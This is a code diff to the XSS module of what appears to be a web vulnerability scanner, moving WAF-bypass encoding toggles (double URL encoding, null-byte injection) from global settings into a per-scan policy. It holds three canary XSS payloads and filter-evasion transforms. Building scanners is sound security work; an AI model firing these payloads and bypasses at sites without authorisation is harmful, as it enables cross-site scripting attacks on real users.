@@ -2,6 +2,7 @@ package xssengine
 
 import (
 	"DORM/bypassers"
+	"DORM/models"
 	"fmt"
 	"strings"
 )
@@ -12,15 +13,16 @@ import (
 // ============================================================
 
 // EncodePayload applies various encoding transformations to a payload
-// to bypass WAF/filter mechanisms.
-func EncodePayload(payload string) []string {
+// to bypass WAF/filter mechanisms. pol is the scan's policy: the
+// Double URL and Null Byte variants are added only when it turns them on.
+func EncodePayload(payload string, pol models.Policy) []string {
 	var results []string
 
 	// Original
 	results = append(results, payload)
 
 	// Double URL encoding — "UEP" toggle in the WAF Bypass sidebar
-	if bypassers.GlobalEncodingConfig.UEPEnabled {
+	if pol.DoubleURL {
 		results = append(results, bypassers.DoubleURLEncode(payload))
 	}
 
@@ -37,7 +39,7 @@ func EncodePayload(payload string) []string {
 	results = append(results, MixedEncode(payload))
 
 	// Null byte prefix/suffix — "Null-Byte Injection" toggle in the WAF Bypass sidebar
-	if bypassers.GlobalEncodingConfig.NullByteEnabled {
+	if pol.NullByte {
 		results = append(results, "%00"+payload)
 		results = append(results, bypassers.InjectNullByte(payload))
 	}
@@ -133,17 +135,22 @@ func MixedEncode(s string) string {
 	return r.Replace(s)
 }
 
-// GenerateEncodedPayloads takes a canary and generates encoding-bypassed payloads.
-func GenerateEncodedPayloads(canary string) []string {
-	basePayloads := []string{
+// EncodingBasePayloads are the payloads GenerateEncodedPayloads encodes.
+// An encoded variant proves XSS only if the server decoded it and one of
+// these came back as is.
+func EncodingBasePayloads(canary string) []string {
+	return []string{
 		fmt.Sprintf(`<script>alert('%s')</script>`, canary),
 		fmt.Sprintf(`"><img src=x onerror=alert('%s')>`, canary),
 		fmt.Sprintf(`"><svg onload=alert('%s')>`, canary),
 	}
+}
 
+// GenerateEncodedPayloads takes a canary and generates encoding-bypassed payloads.
+func GenerateEncodedPayloads(canary string, pol models.Policy) []string {
 	var allEncoded []string
-	for _, p := range basePayloads {
-		allEncoded = append(allEncoded, EncodePayload(p)...)
+	for _, p := range EncodingBasePayloads(canary) {
+		allEncoded = append(allEncoded, EncodePayload(p, pol)...)
 	}
 	return allEncoded
 }
